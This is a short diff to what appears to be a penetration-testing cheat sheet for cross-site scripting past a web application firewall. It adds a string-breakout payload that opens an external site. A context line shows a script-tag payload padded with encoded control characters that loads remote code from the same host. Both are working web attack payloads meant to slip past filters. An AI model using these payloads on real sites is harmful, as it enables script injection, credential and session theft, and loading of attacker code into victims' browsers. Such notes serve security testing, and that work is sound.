@@ -43,6 +43,10 @@ http://yourhost/blah?Parameter="><script src="%0B%1Fhttps://www.aswsec.com/pen-t
 ```
 
 ## Did you break out of a tag and script, iframe, img, a, etc are all blocked by the WAF?
+If you are able to break a string in a script block:
+```js
+"*this.open('https://www.aswsec.com')*
+```
 
 Did they block onerror onload onclick? It is important to remember that the basic events work even with elements not part of html. Try something like this:
 ```html
